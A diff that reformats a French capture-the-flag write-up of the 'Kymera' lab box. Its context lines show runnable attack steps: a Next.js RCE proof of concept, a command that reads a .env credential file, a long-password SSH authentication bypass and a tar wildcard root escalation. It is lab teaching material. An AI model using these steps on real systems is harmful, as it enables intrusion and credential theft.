@@ -1,6 +1,6 @@
-# Writeup — Kymera
+# Writeup - Kymera
 
-**Auteur** : okymi · **Événement** : Nuit Du Hack 2026 · **Catégorie** : Hacking / Hard
+**Auteur** : okymi · **Événement** : Nuit Du Hack 2026 · **Catégorie** : Hacking / Hard · **Points** : 350
 
 
 
@@ -16,15 +16,15 @@ IP cible : `192.168.1.6` · Domaine : `kymera.ndh`
 
 
 
-## Étape 1 — Reconnaissance
+## Étape 1 - Reconnaissance
 
 ### Port scan
 
-```
+```bash
 nmap -sV -p 22,80,443 192.168.1.6
 ```
 
-```
+```text
 PORT    STATE SERVICE  VERSION
 22/tcp  open  ssh      OpenSSH 10.0p2 Debian
 80/tcp  open  http     nginx (redirige → 443)
@@ -38,16 +38,16 @@ d'interface d'administration visible. Dans le pied de page, un lien « Client Po
 pointe vers `https://portal.kymera.ndh`.
 
 Ajouter le vhost :
-```
+```bash
 echo "192.168.1.6 kymera.ndh portal.kymera.ndh" >> /etc/hosts
 ```
 
 ### Identification du portail
 
-```
+```bash
 curl -sI https://portal.kymera.ndh/
 ```
-```
+```text
 X-Powered-By: Next.js
 x-nextjs-cache: HIT
 ```
@@ -56,11 +56,11 @@ Next.js 15.0.3 + React 19.0.0 (confirmé dans les chunks JS).
 
 
 
-## Étape 2 — Foothold : CVE-2025-55182 (React2Shell)
+## Étape 2 - Foothold : CVE-2025-55182 (React2Shell)
 
 ### Présentation de la CVE
 
-**CVE-2025-55182** — *Next.js Server Action RCE via Prototype Pollution*
+**CVE-2025-55182** - *Next.js Server Action RCE via Prototype Pollution*
 
 Les Server Actions de Next.js 15.0.3 / React 19.0.0 désérialisent les payloads
 multipart en objets JavaScript avant d'appeler l'action côté serveur. Un `__proto__`
@@ -72,7 +72,7 @@ de cet en-tête peut être quelconque.
 
 ### Récupérer l'action ID (optionnel)
 
-```
+```bash
 curl -sk https://portal.kymera.ndh/contact \
   | grep -oE '"[0-9a-f]{40,}"' | head -1
 # → "401f2dfc70bb24729280791b72fa30153a4268bea7"
@@ -99,7 +99,7 @@ L'output de la commande revient dans le champ `digest` de la réponse JSON :
 python3 main.py portal.kymera.ndh 'id'
 ```
 
-```
+```text
 [*] Connecting to portal.kymera.ndh:443 (https)
 [+] Command output:
 uid=1000(okymi) gid=1000(okymi) groups=1000(okymi)
@@ -113,14 +113,14 @@ RCE confirmé en tant qu'`okymi` (processus Node.js).
 python3 main.py portal.kymera.ndh 'cat /home/okymi/webapp/.env'
 ```
 
-```
+```text
 DEPLOY_USER=okymi
 DEPLOY_PASS=resilience
 ```
 
 
 
-## Étape 3 — Shell SSH stable
+## Étape 3 - Shell SSH stable
 
 ```bash
 ssh okymi@kymera.ndh
@@ -132,7 +132,7 @@ uid=1000(okymi) gid=1000(okymi) groups=1000(okymi)
 
 
 
-## Étape 4 — Découverte du réseau interne
+## Étape 4 - Découverte du réseau interne
 
 ```bash
 ip route
@@ -152,11 +152,11 @@ Conteneur Alpine interne sur `172.18.0.2:22` avec un serveur SSH paramiko.
 
 
 
-## Étape 5 — user.txt : CVE-2026-123158 (sshhole)
+## Étape 5 - user.txt : CVE-2026-123158 (sshhole)
 
 ### Présentation de la CVE
 
-**CVE-2026-123158** — *Authentication bypass via crypt() truncation on musl libc*
+**CVE-2026-123158** - *Authentication bypass via crypt() truncation on musl libc*
 
 Sur les systèmes Alpine (musl libc), la fonction `crypt()` renvoie `"*"` (indicateur
 d'erreur) lorsque le mot de passe dépasse **256 octets**. Dans les versions OpenSSH
@@ -182,7 +182,7 @@ sshpass -p "$(python3 -c "print('A'*300)")" \
   ssh -o StrictHostKeyChecking=no -p 2222 alpine@127.0.0.1
 ```
 
-```
+```text
 alpine@flagbox:~$ id
 uid=1001(alpine) gid=1001(alpine) groups=1001(alpine)
 
@@ -192,7 +192,7 @@ KYMO{87e2d32d43667d34f21be3d3779ac712}
 
 
 
-## Étape 6 — Escalade de privilèges : tar wildcard injection
+## Étape 6 - Escalade de privilèges : tar wildcard injection
 
 ### Analyse du cron root
 
@@ -216,7 +216,7 @@ Le script lit `/opt/backup/paths.conf` (appartenant à `alpine`, writable), entr
 chaque répertoire et exécute `tar ... *`.
 
 Le glob `*` est expandé par le shell **avant** l'appel à tar. Si des fichiers nommés
-`--checkpoint=1` et `--checkpoint-action=exec=…` existent dans le répertoire,
+`--checkpoint=1` et `--checkpoint-action=exec=...` existent dans le répertoire,
 ils sont passés à tar comme options.
 
 ### Exploitation
@@ -248,7 +248,7 @@ KYMO{43c682b8dca0ae364e9679fa665b7ab6}
 
 ## Résumé de la chaîne
 
-```
+```text
 kymera.ndh:443 (site statique)
   → footer link → portal.kymera.ndh
   → Next.js 15.0.3 identifié
@@ -271,8 +271,8 @@ kymera.ndh:443 (site statique)
 |-|-|
 | nmap | Scan de ports |
 | curl | Vhost discovery, fingerprinting |
-| React2Shell PoC (`main.py`) | CVE-2025-55182 — RCE Next.js |
-| sshpass + ssh | CVE-2026-123158 — bypass Alpine SSH |
+| React2Shell PoC (`main.py`) | CVE-2025-55182 - RCE Next.js |
+| sshpass + ssh | CVE-2026-123158 - bypass Alpine SSH |
 | tar wildcard + cron | Escalade root |
 
 ## MITRE ATT&CK
